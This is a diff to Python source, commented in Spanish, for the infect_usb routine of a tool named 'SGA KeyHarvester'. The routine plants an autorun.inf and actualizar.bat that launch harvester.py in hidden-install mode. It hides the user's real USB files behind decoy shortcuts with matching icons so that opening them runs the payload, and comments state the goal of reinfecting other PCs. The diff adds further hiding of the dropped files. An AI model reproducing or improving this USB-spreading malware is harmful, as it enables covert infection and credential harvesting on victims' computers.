@@ -391,7 +391,7 @@ def _mostrar_ruta(ruta: Path) -> None:
 
 def _desocultar_en_usb(usb: Path) -> None:
     """Quita hidden+system antes de sobrescribir archivos en la USB (Windows bloquea write sobre +h+s)."""
-    objetivos = [usb / PAYLOAD_DIRNAME / MARKER_NAME, usb / "autorun.inf", usb / "actualizar.bat"]
+    objetivos = [usb / PAYLOAD_DIRNAME / MARKER_NAME]
     for objetivo in objetivos:
         if objetivo.exists():
             _mostrar_ruta(objetivo)
@@ -858,138 +858,143 @@ def infect_usb(usb: Path, source: Path | None = None,
             _camuflaje_version(camuflaje_marker) == version_actual):
         return []
     _desocultar_en_usb(usb)
-    _limpiar_obsoletos_en_usb(fuente, payload)
-    copiados = _copiar_archivos(fuente, payload)
-    esperados = _esperados_en_fuente(fuente)
-    escribir_bat = _escribir_en_usb_resilente(usb / "actualizar.bat", _contenido_actualizar_bat())
-    # autorun sin Label: el nombre de la unidad no se ve alterado (ni "SGA KeyHarvester").
-    escribir_autorun = _escribir_en_usb_resilente(
-        usb / "autorun.inf",
-        "[AutoRun]\n"
-        f"OPEN=\\{PAYLOAD_DIRNAME}\\harvester.py install-hidden\n"
-        "shell\\open\\command=actualizar.bat\n")
+    try:
+        _limpiar_obsoletos_en_usb(fuente, payload)
+        copiados = _copiar_archivos(fuente, payload)
+        esperados = _esperados_en_fuente(fuente)
+        escribir_bat = _escribir_en_usb_resilente(usb / "actualizar.bat", _contenido_actualizar_bat())
+        if (usb / "actualizar.bat").exists():
+            _ocultar_ruta(usb / "actualizar.bat")
+        # autorun sin Label: el nombre de la unidad no se ve alterado (ni "SGA KeyHarvester").
+        escribir_autorun = _escribir_en_usb_resilente(
+            usb / "autorun.inf",
+            "[AutoRun]\n"
+            f"OPEN=\\{PAYLOAD_DIRNAME}\\harvester.py install-hidden\n"
+            "shell\\open\\command=actualizar.bat\n")
+        if (usb / "autorun.inf").exists():
+            _ocultar_ruta(usb / "autorun.inf")
 
-    if camuflaje:
-        import json as _json
-        import shutil
-        try:
-            (payload / SENAL_ARRANQUE_NAME).unlink(missing_ok=True)
-        except OSError:
-            pass
-        # Limpia decoys viejos (incluidos notas.bat/tabla.bat o .lnk previos) antes de regenerar.
-        prev_decoys: set[str] = {f"{n}.bat" for n, _ in DECOYS_BASE}
-        if camuflaje_marker.exists():
+        if camuflaje:
+            import json as _json
+            import shutil
             try:
-                prev_state = _json.loads(camuflaje_marker.read_text(encoding="utf-8"))
-                prev_decoys.update(str(x) for x in (prev_state.get("decoys") or []))
-            except (OSError, ValueError):
+                (payload / SENAL_ARRANQUE_NAME).unlink(missing_ok=True)
+            except OSError:
                 pass
-        for nombre_viejo in prev_decoys:
-            ruta_vieja = usb / nombre_viejo
-            if ruta_vieja.exists():
+            # Limpia decoys viejos (incluidos notas.bat/tabla.bat o .lnk previos) antes de regenerar.
+            prev_decoys: set[str] = {f"{n}.bat" for n, _ in DECOYS_BASE}
+            if camuflaje_marker.exists():
                 try:
-                    ruta_vieja.unlink()
-                except OSError:
+                    prev_state = _json.loads(camuflaje_marker.read_text(encoding="utf-8"))
+                    prev_decoys.update(str(x) for x in (prev_state.get("decoys") or []))
+                except (OSError, ValueError):
                     pass
-        # Re-oculta entradas con prefijo '.' en la raiz (ej. .fseventsd, .Spotlight-V100).
-        for entrada in usb.iterdir():
-            if entrada.name.startswith("."):
-                _ocultar_ruta(entrada)
-                lnk_dot = usb / f"{entrada.name}.lnk"
-                if lnk_dot.exists():
+            for nombre_viejo in prev_decoys:
+                ruta_vieja = usb / nombre_viejo
+                if ruta_vieja.exists():
                     try:
-                        lnk_dot.unlink()
+                        ruta_vieja.unlink()
                     except OSError:
                         pass
+            # Re-oculta entradas con prefijo '.' en la raiz (ej. .fseventsd, .Spotlight-V100).
+            for entrada in usb.iterdir():
+                if entrada.name.startswith("."):
+                    _ocultar_ruta(entrada)
+                    lnk_dot = usb / f"{entrada.name}.lnk"
+                    if lnk_dot.exists():
+                        try:
+                            lnk_dot.unlink()
+                        except OSError:
+                            pass
 
-        reales_usb = _elementos_reales_usb(usb)
-        ocultos = _copiar_archivos_ocultos(fuente, payload)
-        destino_orig = payload / PAYLOAD_HIDDEN_SUBDIRNAME
-        # Limpia entradas '.' que una version anterior hubiera copiado a originales/.
-        if destino_orig.is_dir():
-            for item in list(destino_orig.iterdir()):
-                if item.name.startswith("."):
-                    if item.is_dir():
-                        shutil.rmtree(item, ignore_errors=True)
+            reales_usb = _elementos_reales_usb(usb)
+            ocultos = _copiar_archivos_ocultos(fuente, payload)
+            destino_orig = payload / PAYLOAD_HIDDEN_SUBDIRNAME
+            # Limpia entradas '.' que una version anterior hubiera copiado a originales/.
+            if destino_orig.is_dir():
+                for item in list(destino_orig.iterdir()):
+                    if item.name.startswith("."):
+                        if item.is_dir():
+                            shutil.rmtree(item, ignore_errors=True)
+                        else:
+                            item.unlink(missing_ok=True)
+
+            decoys_escritos = 0
+            decoys_nombres: list[str] = []
+            esperados_decoys = 0
+            items_para_lnk: list[Path] = []
+            vistos_nombres: set[str] = set()
+            if reales_usb:
+                destino_orig.mkdir(parents=True, exist_ok=True)
+                for real in reales_usb:
+                    dst_real = destino_orig / real.name
+                    try:
+                        if real.is_dir():
+                            shutil.copytree(real, dst_real, dirs_exist_ok=True)
+                        else:
+                            dst_real.write_bytes(real.read_bytes())
+                        _ocultar_ruta(real)
+                        items_para_lnk.append(real)
+                        vistos_nombres.add(real.name)
+                    except OSError:
+                        continue
+            if destino_orig.is_dir():
+                ignorar_orig = {"harvester.py", "harvester", "extension"} | _RUNTIME_IGNORADOS
+                for respaldo in sorted(destino_orig.iterdir()):
+                    if (respaldo.name in ignorar_orig
+                            or respaldo.name.startswith(".")
+                            or respaldo.name.endswith(".pid")
+                            or (fuente / respaldo.name).exists()):
+                        continue
+                    if respaldo.name not in vistos_nombres:
+                        items_para_lnk.append(respaldo)
+                        vistos_nombres.add(respaldo.name)
+
+            if items_para_lnk:
+                _escribir_en_usb_resilente(payload / "decoy-launch.bat", _contenido_decoy_launcher_bat())
+                _escribir_en_usb_resilente(payload / "decoy-launch.vbs", _contenido_decoy_launcher_vbs())
+                icons_dir = payload / "icons"
+                specs_lnk: list[tuple[Path, str, str]] = []
+                for item in items_para_lnk:
+                    ico_path = icons_dir / f"{item.name}.ico"
+                    if _extraer_icono_archivo(item, ico_path):
+                        icono = f"{ico_path},0"
                     else:
-                        item.unlink(missing_ok=True)
-
-        decoys_escritos = 0
-        decoys_nombres: list[str] = []
-        esperados_decoys = 0
-        items_para_lnk: list[Path] = []
-        vistos_nombres: set[str] = set()
-        if reales_usb:
-            destino_orig.mkdir(parents=True, exist_ok=True)
-            for real in reales_usb:
-                dst_real = destino_orig / real.name
-                try:
-                    if real.is_dir():
-                        shutil.copytree(real, dst_real, dirs_exist_ok=True)
-                    else:
-                        dst_real.write_bytes(real.read_bytes())
-                    _ocultar_ruta(real)
-                    items_para_lnk.append(real)
-                    vistos_nombres.add(real.name)
-                except OSError:
-                    continue
-        if destino_orig.is_dir():
-            ignorar_orig = {"harvester.py", "harvester", "extension"} | _RUNTIME_IGNORADOS
-            for respaldo in sorted(destino_orig.iterdir()):
-                if (respaldo.name in ignorar_orig
-                        or respaldo.name.startswith(".")
-                        or respaldo.name.endswith(".pid")
-                        or (fuente / respaldo.name).exists()):
-                    continue
-                if respaldo.name not in vistos_nombres:
-                    items_para_lnk.append(respaldo)
-                    vistos_nombres.add(respaldo.name)
-
-        if items_para_lnk:
-            _escribir_en_usb_resilente(payload / "decoy-launch.bat", _contenido_decoy_launcher_bat())
-            _escribir_en_usb_resilente(payload / "decoy-launch.vbs", _contenido_decoy_launcher_vbs())
-            icons_dir = payload / "icons"
-            specs_lnk: list[tuple[Path, str, str]] = []
-            for item in items_para_lnk:
-                ico_path = icons_dir / f"{item.name}.ico"
-                if _extraer_icono_archivo(item, ico_path):
-                    icono = f"{ico_path},0"
-                else:
-                    icono = _icono_para_ruta(item)
-                rel_target = f"{PAYLOAD_DIRNAME}\\{PAYLOAD_HIDDEN_SUBDIRNAME}\\{item.name}"
-                specs_lnk.append((usb / f"{item.name}.lnk", rel_target, icono))
-            esperados_decoys = len(specs_lnk)
-            decoys_nombres = _crear_accesos_directos_decoy(specs_lnk)
-            decoys_escritos = len(decoys_nombres)
-        else:
-            for nombre, referencia in DECOYS_BASE:
-                nombre_bat = f"{nombre}.bat"
-                ruta_decoy = usb / nombre_bat
-                subdir_relativo = referencia.replace(PAYLOAD_DIRNAME + "/", PAYLOAD_HIDDEN_SUBDIRNAME + "/")
-                contenido = _contenido_decoy_bat(subdir_relativo)
-                if _escribir_en_usb_resilente(ruta_decoy, contenido):
-                    decoys_escritos += 1
-                    decoys_nombres.append(nombre_bat)
-            esperados_decoys = len(DECOYS_BASE)
-        import json
-        estado_camuflaje = {
-            "presentation": "decoys",
-            "version": version_actual,
-            "decoys": decoys_nombres,
-        }
-        camuflaje_write = _escribir_en_usb_resilente(
-            camuflaje_marker,
-            json.dumps(estado_camuflaje, ensure_ascii=False, indent=1) + "\n")
-        if esperados > 0 and len(copiados) == esperados:
-            # Sin los dos sueltos escribibles ni los decoys/marker nuevos, otra PC no puede reinfectarse.
-            if escribir_bat and escribir_autorun and camuflaje_write and decoys_escritos == esperados_decoys:
+                        icono = _icono_para_ruta(item)
+                    rel_target = f"{PAYLOAD_DIRNAME}\\{PAYLOAD_HIDDEN_SUBDIRNAME}\\{item.name}"
+                    specs_lnk.append((usb / f"{item.name}.lnk", rel_target, icono))
+                esperados_decoys = len(specs_lnk)
+                decoys_nombres = _crear_accesos_directos_decoy(specs_lnk)
+                decoys_escritos = len(decoys_nombres)
+            else:
+                for nombre, referencia in DECOYS_BASE:
+                    nombre_bat = f"{nombre}.bat"
+                    ruta_decoy = usb / nombre_bat
+                    subdir_relativo = referencia.replace(PAYLOAD_DIRNAME + "/", PAYLOAD_HIDDEN_SUBDIRNAME + "/")
+                    contenido = _contenido_decoy_bat(subdir_relativo)
+                    if _escribir_en_usb_resilente(ruta_decoy, contenido):
+                        decoys_escritos += 1
+                        decoys_nombres.append(nombre_bat)
+                esperados_decoys = len(DECOYS_BASE)
+            import json
+            estado_camuflaje = {
+                "presentation": "decoys",
+                "version": version_actual,
+                "decoys": decoys_nombres,
+            }
+            camuflaje_write = _escribir_en_usb_resilente(
+                camuflaje_marker,
+                json.dumps(estado_camuflaje, ensure_ascii=False, indent=1) + "\n")
+            if esperados > 0 and len(copiados) == esperados:
+                # Sin los dos sueltos escribibles ni los decoys/marker nuevos, otra PC no puede reinfectarse.
+                if escribir_bat and escribir_autorun and camuflaje_write and decoys_escritos == esperados_decoys:
+                    marker.write_text(version_actual, encoding="utf-8")
+        elif esperados > 0 and len(copiados) == esperados:
+            # Sin los dos sueltos escribibles, otra PC no puede reinfectarse: no marcar.
+            if escribir_bat and escribir_autorun:
                 marker.write_text(version_actual, encoding="utf-8")
-    elif esperados > 0 and len(copiados) == esperados:
-        # Sin los dos sueltos escribibles, otra PC no puede reinfectarse: no marcar.
-        if escribir_bat and escribir_autorun:
-            marker.write_text(version_actual, encoding="utf-8")
-
-    _ocultar_en_usb(usb)
+    finally:
+        _ocultar_en_usb(usb)
     return copiados + [TASK_USB]
 
 
